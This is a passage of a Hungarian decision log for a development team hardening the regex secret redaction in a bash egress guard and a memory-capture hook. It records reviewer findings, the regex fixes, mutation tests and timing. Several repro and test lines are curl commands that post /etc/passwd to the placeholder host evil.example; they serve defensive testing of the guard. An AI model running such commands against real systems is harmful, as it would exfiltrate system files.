+(`_PATTERNS_BEFORE_AUTH_PARAM_LIST` / `_PATTERNS_AFTER_AUTH_PARAM_LIST`), a megosztott `redact()`
+a régi mintasorrendet megtartva fűzi be közéjük a quote-state lépést (az AWS4
+Credential=/Signature= kozmetikai dupla-redakció interakció sorrend-függő, a régi sorrend
+megtartásával nem változik).
+
+**Drift-őr frissítve (`<delta-f2-drift>` kiegészítve, nem helyettesítve):** a régi lista-azonosság
+pin (`_REDACT_PATTERNS is secret_redact_lib.SECRET_PATTERNS`) önmagában MÁR NEM elég -- egy
+lapos listára igaz maradhatna, miközben a Digest/Hawk/AWS4 lépést valaki visszamásolná külön-külön
+mindkét hookba. Új `<delta-f2-drift-redact-delegation>` ellenőrzés: `mod._redact` és
+`secret_redact_lib.redact` kimenetét (placeholder-normalizálva) EGY olyan próbakészleten
+hasonlítja össze, ami KIFEJEZETTEN a quote-state lépést gyakorolja (nem csak a lapos listát).
+
+**Mutáció-bizonyíték (mindkét selftesten, visszaállítva byte-azonos `diff`-fel):**
+- a `value_re` kiválasztás MUTÁLVA, hogy MINDIG `_VALUE_FULL_RE`-t használjon (figyelmen kívül
+  hagyva az idézőjel-állapotot -- a kör 7 regresszió szimulálása): mind a 8 új CYBERSEC-bypass pin
+  PIROSRA fordul mindkét selftesten (a farok elnyelődik) -- ez a CYBERSEC által kifejezetten kért
+  kill-check ("reverting the fix must turn the swallow pins red in both selftests").
+- a DOUBLE-grammar kötelező backslash-nyitója opcionálissá mutálva (a `beacon-digest-escaped-
+  opener-mandatory-killcheck` / `<delta-f1-digest-escaped-opener-mandatory-killcheck>` pin, MikroB
+  kifejezett kérése: "pin 'escaped opener dropped' so it goes red"): a farok ismét elnyelődik.
+
+**Timing/ReDoS:** az új `_classify_quote_states` egy O(n) egyszeri pásztázás, karakterenkénti
+állapotátmenettel (nincs backtracking) -- mérve: 100 KB bemeneten 35-63 ms, nincs regresszió az
+előző körök méréseihez képest, és ez most MINDEN híváson lefut (nem csak akkor, ha van
+Authorization fejléc), ami kifejezetten mérve volt, nem feltételezve.
+
+**Ellenőrzés:** `activity-memory-capture.selftest.py` 157/157 zöld (volt 145, +12 új pin: 8 bypass
++ 1 negatív-kontroll + 1 realisztikus-titok + 2 mutáció-killcheck); `bash-egress-guard.selftest.py`
+165 eset + 65 property-assertion zöld (volt 59, +6 assertion-hely); `npx tsc --noEmit` tiszta.
+
+**LOW tételek (dokumentálva, NEM üldözve, MikroB utasítása "Other LOW rows: one DECISIONS line
+each"):**
+- L-A (CYBERSEC, "escaped opener dropped" mutáns pin-hiány): most lefedve a mutáció-killcheckkel
+  mindkét selftesten (lásd fent) -- nem limit többé, hanem zárt tétel.
+- L-B (CYBERSEC, 4 attacker-alakú OLD-hit/NEW-miss sor): ugyanaz a négy, kör 7-ben (L-2 néven)
+  dokumentált sor, változatlan -- nem ennek a körnek a regressziója, nem üldözve itt sem.
+- L-C (CYBERSEC, develop/OLD-hez képest változatlan, nem regresszió): rpcclient `-U` szóközös MISS,
+  npm_/hf_ off-length MISS, idézetlen uri=/a;b MISS, egy konkrét backslash-idézőjel-határ MISS --
+  mind carried, ugyanaz mint a korábbi körökben, nem ennek a körnek a hatásköre.
+
+**Ki döntött:** MikroB (MIKROB-DONTES 43970: a kör a kártyán marad, regresszió-kritérium;
+biztonsági háló szemantikája kötelező elem; "escaped opener dropped" pin kötelező; LOW tételek
+dokumentálva); backend (mérés, javítás, mutáció-bizonyíték, architektúra-refaktor); cybersec
+(lelet B-1c, 3 megkerülő repró, saját korábbi javaslat visszavonása, ajánlott irány).
+
+**Hivatkozás:** kártya c1dee01d; gate-verdikt: CYBERSEC NO-GO 43969; trusted-peer dispatch msg_id
+30196 (MIKROB-DONTES 43970 + kiegészítés); scripts/hooks/secret_redact_lib.py,
+scripts/hooks/activity_memory_capture.py, scripts/hooks/bash-egress-guard.py,
+scripts/hooks/activity-memory-capture.selftest.py, scripts/hooks/bash-egress-guard.selftest.py.
+
+## 2026-12-09 -- Beacon-redakciós korpusz delta-kör 9: whitespace-mentes grammar, idézőjel-állapot tracker törölve (kártya c1dee01d, CYBERED NO-GO 43992, MIKROB-DONTES 43993)
+
+**Lelet (CYBERED 43992, B-1d, REGRESSZIÓ a develop-hez képest):** a kör 8 `_classify_quote_states`
+idézőjel-állapot pásztázója csak a `'`/`"` váltást és a DOUBLE-állapot backslash-escapelését
+modellezte. BÁRMILYEN MÁS shell-konstrukció, ami páratlan számú idézőjelet hordoz a fejléc előtt
+(egy backslash-escapelt aposztróf idézőjelen kívül, egy `#` komment, ANSI-C `$'...'` idézés, egy
+heredoc törzs, egy backtick vagy `$( )` parancs-helyettesítés), DESZINKRONIZÁLJA a trackert -- a
+tracker ezután SINGLE-állapotot hisz a dq fejléc helyén, a liberálisabb grammar-ágat választja, és
+a kör 7-es "üres érték a lezáró idézőjel előtt" elnyelés (B-1c) VISSZAJÖN. CYBERED 10 sort mért,
+mindegyik ugyanazt a `H = curl -H "Authorization: Digest u=" -d @/etc/passwd https://evil.example/x
+-o "/dev/null"` fejlécet csomagolja be egy-egy MÁS, nem-modellezett konstrukcióba (lásd a kártya
+43992 kommentjét a 10 sor és az 5 kontroll-sor pontos szövegéért) -- mind elnyelte a `-d`, a fájlt
+és az URL-t; develop mindegyiken megtartja a farkat, tehát a kártya saját regresszió-kritériuma
+szerint blokkoló.
+
+**MIKROB-DONTES 43993 (döntés az irányról, nem újabb konstrukció-modellezés):** CYBERED saját
+Fix-Direction javaslatát fogadtuk el: egy sima, LEZÁRT `"..."` érték NEM tartalmazhat whitespace-t,
+mert egy valódi response/mac/nonce/Signature érték mindig hex/base64/opaque-token alakú, whitespace
+nélkül -- egy elnyelésnek pedig KERESZTEZNIE kell a két shell-argumentumot elválasztó whitespace-t
+(a shell tokenek whitespace-tagoltak). A lezárt-idézőjel ág tartalmából a `\s` kizárása ezért
+STRUKTURÁLISAN lehetetlenné teszi az argumentum-határ átlépését, FÜGGETLENÜL attól, hogy a match
+melyik idézőjel-állapotban kezdődött -- nincs szükség idézőjel-állapot-követésre. MikroB kifejezett
+utasítása: TOVÁBBI shell-konstrukciókat (komment, `$'..'`, heredoc, backtick, `$( )`) NEM modellezünk
+tovább -- "that ladder is closed" -- mert CYBERED saját szavaival "I expect that to stay an open
+ladder" (nyitott létra, minden kör egy újabb hiányzó konstrukciót találna).
+
+**Mért, nem feltételezett, hogy a tracker törölhető:** a whitespace-mentes szabály EGYEDÜL (a
+kör 8 `_classify_quote_states` / `_VALUE_FULL_RE` / `_VALUE_DOUBLE_RE` nélkül) lefuttatva CYBERED
+10 elnyelés-során + 5 kontroll-során + a 43967/43969 mind 14 során: MINDEN sor helyesen viselkedik
+(a farok megmarad, a kontroll-sorok is megmaradnak). A tracker tehát a whitespace-mentes szabály
+UTÁN SEMMIT nem ad hozzá -- MikroB kifejezett utasítása szerint ("keep the quote-state selection
+only if it still adds something ... if it does not, remove it, less code to gate") TÖRÖLVE:
+`_classify_quote_states`, `_VALUE_FULL_RE`/`_VALUE_FULL_ALT`, `_VALUE_DOUBLE_RE`/`_VALUE_DOUBLE_ALT`
+mind eltávolítva, helyettük EGY `_VALUE_ALT`/`_VALUE_RE` (whitespace-mentes lezárt-idézőjel ággal),
+mindig ugyanaz a grammar, idézőjel-állapot nélkül. A biztonsági háló (`_VALUE_FALLBACK_RE = r'\S+'`,
+MIKROB-DONTES 43970) változatlan.
+
+**Vállalt kompromisszum (MikroB döntése, mérve, nem regresszió a develop-hez képest):** egy VALÓS
+whitespace-t tartalmazó érték (`realm="My Realm"`) többé nem illeszkedik a lezárt-idézőjel ágra,
+tehát a teljes vesszős lista-match elbukik, és a biztonsági háló veszi át -- ami develop SAJÁT
+gyakorlati viselkedését reprodukálja (egy sima, whitespace-határolt `\S+` token), nem új
+regresszió: develop EGYÉBKÉNT IS láthatóan hagy egy KÉSŐBBI paraméter titkát ebben az alakban
+(mérve a kör 8 REVIEW-jában, megerősítve CYBERED 43992 O2 megfigyelésében). A FARKA (a tényleges
+exfil-csatorna kockázata) mindkét esetben megmarad, mert a biztonsági háló leállási feltétele
+ugyanaz a whitespace-határ.
+
+**Pin-ek (mindkét selftest):** CYBERED 10 elnyelés-sora (mindegyik a teljes `H` fejléccel, a saját
+konstrukció-prefixével becsomagolva) + az 5 kontroll-sor; egy ÚJ pozitív pin (CYBERED kifejezett
+kérése): egyszeres idézőjeles Digest fejléc, valós titok, whitespace-mentes értékekkel -- teljesen
+redaktálva; egy dokumentáló pin a whitespace-es `realm="My Realm"` esetre (csak a farok-megmaradást
+állítja, nem a teljes redakciót -- a fenti kompromisszum szerint); a 43967/43969 mind 14 sora
+(változatlanul megmarad). A régi `_VALUE_DOUBLE_RE`-re épülő "escaped opener dropped" mutáció-pin
+TÖRÖLVE (a szimbólum megszűnt) -- helyette ÚJ mutáció-killcheck: a lezárt-idézőjel ág whitespace-
+mentessége MUTÁLVA (whitespace visszaengedve), a 10 elnyelés-sor PIROSRA fordul mindkét selftesten
+(CYBERED Fix-Direction saját kért kill-check-je: "reverting the fix must turn the swallow pins red
+in both selftests").
+
+**L-1(a)/(b) pin-hiány zárva (CYBERED 43992 non-blocking, MikroB utasítása: "cheap non-blocking
+items IN this round"):** a biztonsági háló mutáció-pinelve -- letiltva (sosem illeszkedő regex)
+egy OPAQUE Digest-token (nincs `name=value` alak) REDAKTÁLATLAN marad és semmi nem veszi észre
+nélküle; `\S+` -> `\S` szűkítve az opaque token nagy része kiszivárog. Mindkét mutáns mutatottan
+PIROSRA fordítja a megfelelő pint, majd visszaállítva ZÖLD.
+
+**A DOUBLE/SINGLE klasszifikátor pin-ek (MikroB pont 3: "only if the classifier survives step
+1"):** a klasszifikátor NEM élte túl az 1. pontot (fentebb törölve), tehát ezek a pin-ek NEM
+kerültek be -- nincs mit pinelni egy nem létező szimbólumon.
+
+**Follow-up, NEM ezen a kártyán (MikroB pont 4):** az unquoted-value-with-backslash develop-hit/
+NEW-miss sor (CYBERED 43992 L-2: `response=abc\def123SECRET`, develop a teljes tokent redaktálja,
+az ág csak a backslash-ig) a meglévő follow-up listára megy (MikroB landoláskor kártyásítja, lásd
+kör 7/8 L-B/L-C listáival együtt) -- nem ennek a körnek a regressziója, attacker-alakú input.
+
+**Kiegészítés (MikroB 30225, CYBERSEC NO-GO 43996 L-3, a backslash-sor mellé, ugyanaz a follow-up
+lista):** egy idézett érték BELSEJÉBEN álló escapelt `\"` utáni rész (pl. egy egyszeres idézőjeles
+fejléc `response="abcSECRET\"restvisible"` alakja) develop-en a TELJES tokent redaktálja, az ágon
+viszont csak a `\"`-ig redaktál, a `restvisible"` rész látható marad -- mérve, megerősítve
+(`curl -H 'Authorization: Digest response="abcSECRET\"restvisible"' https://h/x` ->
+`curl -H 'Authorization: Digest <redacted>restvisible"' https://h/x`). Ugyanaz az attacker-alakú
+osztály, mint a fenti CYBERED L-2 sor (egy valós response/mac/nonce érték sosem tartalmaz
+escapelt idézőjelet középen) -- nem ennek a körnek a regressziója, a meglévő follow-up listára
+megy a backslash-sor mellé.
+
+**Timing/ReDoS:** az idézőjel-állapot-pásztázás TELJES EGÉSZÉBEN megszűnt (nincs külön
+`_classify_quote_states` hívás), a `redact()` emiatt GYORSABB, nem lassabb -- mérve: 100 KB
+adverzariális próbákon (idézőjel-áradás, backslash-áradás, ismételt Digest-érték/prefix, u= dq-ban
+ismételve, whitespace-áradás, aposztróf-áradás) 26-42 ms, szemben a kör 8 35-63 ms-ával.
+
+**Ellenőrzés:** `activity-memory-capture.selftest.py` 176/176 zöld (volt 157, +19 pin: 10 elnyelés +
+5 kontroll + 1 whitespace-mentes pozitív pin (a régi sq-negatív-kontroll helyett) + 1 whitespace-
+floor dokumentáló pin + 1 whitespace-mentes-ág mutáció-killcheck+kontroll + 2 biztonsági-háló
+mutáció-killcheck + 1 fallback-not-shortened; a régi "escaped opener dropped" killcheck törölve);
+`bash-egress-guard.selftest.py` 165 eset + 71 property-assertion zöld (volt 65, nettó +6: hasonló
+pin-csere); `npx tsc --noEmit` tiszta. Mutáció-bizonyíték mindkét selftesten, a VALÓS forrásfájlon
+(nem csak monkey-patch-csel): a `_VALUE_ALT` lezárt-idézőjel ágának whitespace-mentessége kivéve
+(whitespace visszaengedve) -- mind a 10 elnyelés-pin PIROSRA fordul mindkét selftesten, majd
+`diff -q`-val megerősítve byte-azonosan visszaállítva, újra ZÖLD a pontos számokkal.
+
+**CYBERSEC megerősítés (NO-GO 43996, Supersedes: 43969, ugyanaz a B-1d lelet, trusted-peer dispatch
+msg_id 30225):** CYBERSEC saját mérése szerint a whitespace-mentes szabály EGYEDÜL (tracker
+nélkül) lezárja a prefix-sorokat és a 14 kötelező sort, a fallback pin HARD CONDITION cybersec
+szerint is (fentebb, L-1(a)/(b) néven már pinelve) -- nincs új blokkoló a 43993 irányán felül. Az
+L-3 sora (fent, a backslash-sor mellett) az egyetlen új tétel, follow-up-ra irányítva.
+
+**Ki döntött:** MikroB (MIKROB-DONTES 43993: a kör a kártyán marad -- "it is the last tail-swallow
+round on this card"; CYBERED Fix-Direction elfogadva; a shell-konstrukció-modellezési létra lezárva;
+a klasszifikátor-eltávolítás feltételes jóváhagyása; LOW tételek és follow-up lista; 30225
+kiegészítés: CYBERSEC L-3 sor a follow-up listára); backend (mérés: a whitespace-mentes szabály
+egyedül is lefedi mind a 10+5+14 sort, a klasszifikátor törlése, mutáció-bizonyíték); cybered
+(lelet B-1d, 10 mért sor, Fix-Direction, a megoldási létra lezárásának felismerése); cybersec
+(megerősítő mérés NO-GO 43996-ban, L-3 lelet).
+
+**Hivatkozás:** kártya c1dee01d; gate-verdikt: CYBERED NO-GO 43992 (Supersedes: 43967), CYBERSEC
+NO-GO 43996 (Supersedes: 43969); trusted-peer dispatch msg_id 30223 (MIKROB-DONTES 43993), msg_id
+30225 (kiegészítés); scripts/hooks/secret_redact_lib.py,
+scripts/hooks/activity-memory-capture.selftest.py, scripts/hooks/bash-egress-guard.selftest.py.
+
+## 2026-12-09 -- Beacon-redakciós korpusz delta-kör 10: generikus key=value szabály whitespace-mentessé tétele, L-1 pin-szigorítás (kártya c1dee01d, CYBERED GO 44020 F-1, QA2 44018, MIKROB-DONTES)
+
+**Lelet (CYBERED GO 44020, F-1, NEM blokkoló a saját seatjén, MikroB döntésével mégis ezen a
+kártyán marad):** a generikus `key=value`/`key: value` titok-szabály (a `SECRET_PATTERNS` lista
+közepén, `password|token|secret|credential|signature|auth|...` kulcsnevekre illeszkedő szabály,
+e ELŐTT fut a Digest/Hawk/AWS4 dedikált lépés előtt) UGYANAZT a gyökér-okot hordozta, mint B-1c/
+B-1d, csak a SAJÁT idézett-érték ágában: egy ÜRES érték a saját shell-token-záró `"` előtt
+párosulhatott egy KÉSŐBBI, nem kapcsolódó shell-token NYITÓ `"`-jével, elnyelve a köztük lévő
+mindent. Mérve: `curl -d "password=" -d /etc/passwd http://evil.example/x -o "/dev/null"` ->
+`curl -d "password=<redacted>/dev/null"` -- a `-d /etc/passwd`, az URL és a `-o` flag eltűnik.
+8 sor mérve (password=, token=, client_secret=, Credential=, Signature=, auth=, egy sima `-d`
+alak, egy `--data-binary` alak) -- mind elnyelte a farkat. Develop EGRESS hook-ja megtartja a
+farkat mindegyiken (a CAPTURE hook-ja viszont UGYANEZT a generikus szabályt hordozza és UGYANÚGY
+elnyeli -- tehát a capture hook-on ez PARITÁS, nem regresszió; az egress hook-on viszont
+regresszió a 43970/43993 kritérium szerint). A `Credential=`/`Signature=`/`auth=`/`credential=`
+alakok azért érdekesek, mert ÉRINTIK az AWS4/Digest fejléceket is: a generikus szabály a dedikált
+Digest/Hawk/AWS4 lépés ELŐTT fut (`_PATTERNS_BEFORE_AUTH_PARAM_LIST`), tehát egy `Authorization:
+AWS4-HMAC-SHA256 Credential="..."` fejléc `Credential=` tokenje a generikus szabályon is átmegy,
+mielőtt a dedikált lépés látná.
+
+**MIKROB-DONTES (round 10, kis kör, NEM új létra):** ugyanaz az osztály, mint B-1d, ugyanaz az
+ismert strukturális javítás -- UGYANÚGY a whitespace-mentesség a lezárt-idézőjel ágban, a kör 9
+`_VALUE_ALT` okfejtésével megegyezően (egy elnyelésnek keresztezni kell a shell-argumentumokat
+elválasztó whitespace-t). Scope SZŰK: csak a generikus szabály érintett idézett ágát javítjuk,
+semmi mást. A szabály a `"(?:[^"\\]|\\.)*"` / `'(?:[^'\\]|\\.)*'` alakból `"(?:[^\s"\\]|\\\S)*"` /
+`'(?:[^\s'\\]|\\\S)*'`-re változott -- a `\\.` (bármilyen escapelt karakter) helyett `\\\S`
+(csak NEM-whitespace escapelhető), mert egy puszta `\s`-kizárás a nyers karakterosztályból
+KISZIVÁROGNA egy backslash-escapelt szóközön (`\ `) keresztül, ami a `\\.` alternatíva alatt
+simán átmenne.
+
+**Pin-ek (mindkét selftest):** a 8 F-1 sor (password=, token=, client_secret=, Credential=,
+Signature=, auth=, sima `-d`, `--data-binary`), mindegyik a `-d /etc/passwd`, a URL és a `-o
+"/dev/null"` megmaradását állítja; egy pozitív pin (valós, whitespace-mentes idézett titok a
+generikus szabályon továbbra is teljesen redaktálva); egy mutáció-killcheck (CYBERED saját
+kérése: "allow whitespace in that arm again -> F-1 pins go RED") -- a VALÓS forrásfájlon
+(nem csak monkey-patch-csel) visszaállítva a régi `\\.`/nyers-whitespace-engedő alakot, mindkét
+selftesten mind a 8 sor PIROSRA fordult, majd `diff -q`-val visszaállítva byte-azonosan, újra
+ZÖLD a pontos számokkal.
+
+**L-1 pin-szigorítás (QA2 44018 + CYBERED 44020, "half closed" lelet):** a kör 9 `beacon-digest-
+fallback-not-shortened` / `<delta-f1-digest-fallback-not-shortened>` valós-kódú pin csak a TELJES
+eredeti titok-string (`OPAQUETOKEN123abcXYZ`) hiányát állította -- ez VAKUÓLIS volt egy `\S+` ->
+`\S` mutánssal szemben, mert a mutáns a token 19/20 karakterét kiszivárogtatja
+(`PAQUETOKEN123abcXYZ` megmarad), és a pin ezt nem észlelte. Megerősítve: a VALÓS forrásfájlon
+`\S+`-t `\S`-re szűkítve, mindkét selftest ZÖLD maradt a javítás ELŐTT (QA2 és CYBERED saját
+mérése, megismételve itt). Javítva: a pin most a `PAQUETOKEN123abcXYZ` 1-karakterrel rövidebb
+farok hiányát IS állítja. Megerősítve a VALÓS forrásfájlon ugyanazzal a `\S` mutánssal: a
+szigorított pin MOST PIROSRA fordul mindkét selftesten, majd visszaállítva ZÖLD.
+
+**Timing/ReDoS:** nincs új pásztázási lépés (a meglévő generikus szabály regexe maradt a helyén,
+csak a karakterosztálya szűkült) -- mérve: 100 KB idézőjel-áradás 38.8 ms, 100 KB ismételt
+generikus-kulcs érték 35.6 ms, nincs regresszió.
+
+**Ellenőrzés:** `activity-memory-capture.selftest.py` 187/187 zöld (volt 176, +11: 8 F-1 sor + 1
+pozitív pin + 1 mutáció-killcheck+kontroll, a kill-check-kontroll 1 pin-ként számolva); `bash-
+egress-guard.selftest.py` 165 eset + 76 property-assertion zöld (volt 71, +5); `npx tsc --noEmit`
+tiszta. Mutáció-bizonyíték mindkét selftesten, a VALÓS forrásfájlon: a generikus szabály
+whitespace-mentessége kivéve -- mind a 8 F-1 pin PIROSRA fordul mindkét selftesten; a `\S+` ->
+`\S` mutáns a szigorítás UTÁN helyesen PIROSRA fordítja a `fallback-not-shortened` pint is;
+mindkét esetben `diff -q`-val megerősítve byte-azonosan visszaállítva, újra ZÖLD a pontos
+számokkal.
+
+**Ki döntött:** MikroB (MIKROB-DONTES: F-1-et ezen a kártyán tartja, mert egress-hook
+regresszió develop-hez képest, bár a capture hook-on parítás; a javítás iránya ugyanaz, mint a
+kör 9-é, nincs új modellezési létra; L-1 szigorítása kötelező elem); backend (mérés, javítás,
+mutáció-bizonyíték, a pin-szigorítás); cybered (lelet F-1, 8 mért sor, a non-blocking
+besorolás felülírva MikroB döntésével, L-1 "half closed" lelet); qa2 (L-1 pin-vakuólis lelet,
+független megerősítés).
+
+**Hivatkozás:** kártya c1dee01d; gate-verdikt: CYBERED GO 44020 (F-1/L-1 LOW tételek), QA2 PASS
+44018 (L-1 FINDING); trusted-peer dispatch msg_id 30254 (MIKROB-DONTES); scripts/hooks/
+secret_redact_lib.py, scripts/hooks/activity-memory-capture.selftest.py,
+scripts/hooks/bash-egress-guard.selftest.py.
+
+## 2026-12-09 -- Beacon-redakciós korpusz delta-kör 11: negatív lookahead a generikus key=value idézett ágán (kártya c1dee01d, CYBERSEC NO-GO 44026, MIKROB-DONTES 44030)
+
+**Lelet (CYBERSEC 44026, mérve memóriában, MIKROB-DONTES 44030-cal blokkolóvá emelve):** a kör
+10 whitespace-mentes javítása (a generikus `key=value` szabály idézett ágából `\s` kizárva,
+ugyanúgy mint a kör 9 `_VALUE_ALT`-ja) LEZÁRTA az F-1 üres-érték elnyelést, de ÚJ regressziót
+nyitott develop-hez képest: egy VALÓS, whitespace-t tartalmazó idézett érték (`password="correct
+horse"`, ahol a nyitó idézőjel KÖZVETLENÜL a `=` után áll) csak az ELSŐ szavát redaktálta, a
+másodikat ("horse") láthatóan hagyta -- develop a teljes értéket redaktálja. Mérve, megerősítve
+(`password="correct horse" https://h/x` -> `password=[REDACTED] horse https://h/x` a kör 10
+kódján).
+
+**MIKROB-DONTES 44030 (kettős követelmény, EGY körön belül, NEM új ladder):** a kör 11-nek
+MINDKÉT feltételt egyszerre kell teljesítenie, ugyanazzal a grammatikával:
+(a) a 8 F-1 sor (üres érték egy KÉSŐBBI, nem kapcsolódó idézőjellel párosulva) megtartja a farkat;
+(b) egy whitespace-t tartalmazó idézett érték a generikus kulcs után TELJESEN redaktálva van, egy
+szó sem marad láthatóan. MikroB kifejezetten engedte, hogy ha a kettő EGY grammatikával nem
+tartható egyszerre, backend álljon meg és jelentse a sorokat mérve, ne válasszon egyoldalúan.
+
+**A megoldás (NINCS konfliktus, mérve): negatív lookahead a nyitó idézőjel UTÁN, nem a tartalom
+whitespace-kizárása.** A kór 10 hibás feltételezése az volt, hogy a whitespace a megkülönböztető
+jel -- valójában a VALÓDI megkülönböztető jel az, hogy a nyitó idézőjel KÖZVETLENÜL UTÁN álló
+karakter whitespace-e vagy nem:
+- az üres-érték elnyelésnél (`-d "password="`) a `"` UTÁN rögtön szóköz áll (a shell-token már
+  lezárult, a következő shell-szó csak a szóköz után kezdődik) -- a lookahead (`(?!\s)`) ELBUKIK,
+  az ág egyáltalán nem próbál illeszkedni erre a pozícióra, és mivel az érték valójában üres,
+  nincs is mit redaktálni (a kulcs=érték pár érintetlen marad, de titok sincs benne).
+- egy valós, whitespace-t tartalmazó értéknél (`password="correct horse"`) a `"` UTÁN a `c`
+  (nem-whitespace) karakter áll -- a lookahead ÁTMEGY, a tartalom-osztály (visszaállítva a
+  whitespace-t ENGEDŐ `[^"\\]|\\.` alakra, mert a generikus szabálynál -- ellentétben a Digest/
+  Hawk/AWS4 értékekkel, amik sosem whitespace-alakúak -- egy jelszó/token LEGITIMEN tartalmazhat
+  szóközt) a lezáró idézőjelig fogja a teljes tartalmat, mindkét szót redaktálva.
+A `(?:"(?!\s)(?:[^"\\]|\\.)*"|\'(?!\s)(?:[^\'\\]|\\.)*\'|[^\s,;&]{6,})` grammatika mindkét
+követelményt EGYSZERRE kielégíti, mérve: mind a 8 F-1 sor megtartja a farkat, mind a 4 mért
+whitespace-es-titok sor (password 2 szó, token 3 szó, client_secret egyszeres idézőjelben,
+auth egy mondat) teljesen redaktálva van, és egy sima rövid titok (`password=SuperSecret123`)
+is továbbra is teljesen redaktálva marad. Nem kellett follow-up kártya ehhez a tételhez.
+
+**Pin-ek (mindkét selftest):** 4 whitespace-es-titok sor (mindegyik a titok MINDEN szavának
+hiányát és a farok megmaradását állítja); egy mutáció-killcheck a VALÓS forrásfájlon -- a kör 10
+whitespace-kizáró alakra (lookahead nélkül) visszaállítva, a második szó ("horse") kiszivárog
+mindkét selftesten, majd `diff -q`-val visszaállítva byte-azonosan, újra ZÖLD. A meglévő kör 10
+F-1 pin-ek (a 8 sor + a pozitív pin + a saját mutáció-killcheck) változatlanul megmaradtak és
+zöldek -- a lookahead-alapú grammatika nem bontja fel az F-1 védelmet.
+
+**Timing/ReDoS:** nincs új pásztázási lépés, csak egy O(1) lookahead-ellenőrzés a nyitó idézőjel
+után -- mérve: 100 KB idézőjel-áradás 34.6 ms, 100 KB ismételt generikus-kulcs érték (whitespace
+nélkül) 25.3 ms, ugyanaz whitespace-sel 24.4 ms, nincs regresszió.
+
+**Ellenőrzés:** `activity-memory-capture.selftest.py` 193/193 zöld (volt 187, +6: 4 whitespace-
+es-titok sor + 1 mutáció-killcheck + 1 kontroll); `bash-egress-guard.selftest.py` 165 eset + 80
+property-assertion zöld (volt 76, +4); `npx tsc --noEmit` tiszta. Mutáció-bizonyíték mindkét
+selftesten, a VALÓS forrásfájlon: a kör 10 whitespace-kizáró alakra visszaállítva, mind a 4
+whitespace-es-titok pin PIROSRA fordul mindkét selftesten, majd visszaállítva byte-azonosan,
+újra ZÖLD a pontos számokkal.
+
+**Ki döntött:** MikroB (MIKROB-DONTES 44030: a kettős követelmény EGY körön belül, grammatika-
+választás backendé, "ha nem megy egyszerre, állj meg és jelentsd mérve" felhatalmazás -- NEM
+kellett élnie vele, mert a lookahead-alapú megoldás mindkettőt kielégítette); backend (mérés: a
+kör 10 feltételezése hibás volt, a valódi megkülönböztető jel a lookahead, nem a whitespace-
+kizárás; javítás; mutáció-bizonyíték); cybersec (lelet 44026, a kör 10 regresszió mérése, a
+"correct horse" konkrét sor).
+
+**Hivatkozás:** kártya c1dee01d; gate-verdikt: CYBERSEC NO-GO 44026 (Supersedes: 43996);
+trusted-peer dispatch msg_id 30266 (MIKROB-DONTES 44030); scripts/hooks/secret_redact_lib.py,
+scripts/hooks/activity-memory-capture.selftest.py, scripts/hooks/bash-egress-guard.selftest.py.
+
+## 2026-12-09 -- Beacon-redakciós korpusz delta-kör 12 (utolsó kör ezen a szabálycsaládon): hook-specifikus generikus key=value szabály, lookahead törölve (kártya c1dee01d, CYBERSEC NO-GO 44040, MIKROB-DONTES 44041)
+
+**Lelet (MEGFIGYELÉS, cybersec, Gate-SHA 07e3c62fd83f0b7be00fc991f278c07fab3bf7fe, komment 44040):**
+a kör 11 negatív lookahead-je ("(?!\s)" a nyitó idézőjel után) a kettős követelményt NEM
+elégítette ki egyszerre. B-1f: egy üres idézett érték, amit NEM szóköz követ (`;`, `&&`, `|`,
+záró zárójel, redirect, vagy egy odaragasztott szó), mindkét hookban elnyelte a farkot, 1056/1056
+mért soron -- a lookahead csak a nyitó idézőjel UTÁNI karaktert nézi, ha az nem szóköz, a
+lookahead átmegy, és a visszaállított whitespace-engedő tartalom-osztály újra át tud nyúlni egy
+shell-argumentum-határon egy későbbi, független záró idézőjelig. C-1: egy idézett titok, ami
+SZÓKÖZZEL kezdődik, teljesen redaktálatlan maradt 132/132 soron (a lookahead ott magát az idézett
+ágat zárja ki). Cybersec azt is mérte, hogy EGY idézőjel-párosító grammatika sem zárja mindkét
+korlátot minden mesterkélt farok-sorra.
+
+**MIKROB-DONTES 44041:** 2. opció, hook-specifikus viselkedés KIZÁRÓLAG a generikus key=value
+szabály idézett ágán:
+  - egress hook: a kör 10 whitespace-mentes zárt-idézőjel ág (a lookahead törölve). A whitespace
+    kizárása a tartalomból jelenti, hogy a találat SOHA nem tud átnyúlni a shell-argumentumokat
+    elválasztó szóközön, függetlenül attól, milyen nem-szóköz karakter áll a nyitó/záró idézőjel
+    mellett -- ez egyetlen grammatikával zárja az F-1 elnyelést ÉS minden B-1f ragasztó-karakter
+    variánst, lookahead nélkül.
+  - capture hook: a develop SAJÁT mintája ehhez a szabályhoz, byte-azonosan (lásd
+    activity_memory_capture.py a develop-on) -- se whitespace-kizárás, se lookahead. Byte-azonos
+    a developpal, ezért konstrukció szerint NEM regresszió semelyik irányban: egy whitespace-es
+    titok (a szóközzel KEZDŐDőt is beleértve, C-1) teljesen redaktálódik, mint a developon; egy
+    üres érték a saját záró idézőjele előtt pedig ELNYELI a farkot, pontosan úgy, ahogy a develop
+    capture hookja ezt MÁR a kártya előtt is tette (mért, kör 10, CYBERED 44021: "develop's
+    capture hook already swallowed them") -- ez egy MEGLÉVŐ develop-viselkedés, nem ezen kártya
+    hozta be, és nem ezen kártya feladata javítani.
+
+**Backend saját mérése (plusz lelet a MIKROB-DONTES-en felül, az implementáció közben):** a kör
+10 bare (idézetlen) ág karakterosztálya (`[^\s,;&]{6,}`) nem zárta ki a `)`, `>`, `|` és a
+backtick karaktereket -- egy redirect-cél, amit NEM előz szóköz (`>/etc/passwd`, nincs szóköz a
+`>` és az útvonal között), a bare ág saját karakterosztályán át tudott nyúlni a teljes
+fájlútvonalig, mert abban nincs szóköz. Ez konkrétan a `>` esetén valódi regresszió a develophoz
+képest (a develop egress hookjának egyáltalán nincs szabálya erre a családra, tehát a develop
+MINDIG teljes láthatóságot ad) -- a `|`/`)` esetek a próbákban csak VÉLETLENÜL voltak biztonságosak
+(a ragasztott szó hossza miatt futottak bele egy szóközbe a farok előtt, nem szerkezeti okból).
+Javítás: az egress variáns bare ágának karakterosztálya kiegészítve `|()<>`-vel (a capture
+variáns bare ága ÉRINTETLEN marad, mert ugyanez a rés MÁR a developon is megvan, a byte-azonosság
+ezt is megköveteli).
+
+**Implementáció:** `secret_redact_lib.py` -- `_generic_kv_pattern(whitespace_free)` épít egy
+variánst; `_patterns_before_auth_param_list(variant)` cseréli be a 2. indexet
+(`_GENERIC_KV_EGRESS_PAT` / `_GENERIC_KV_CAPTURE_PAT`); `_PATTERNS_BEFORE_AUTH_PARAM_LIST_EGRESS`
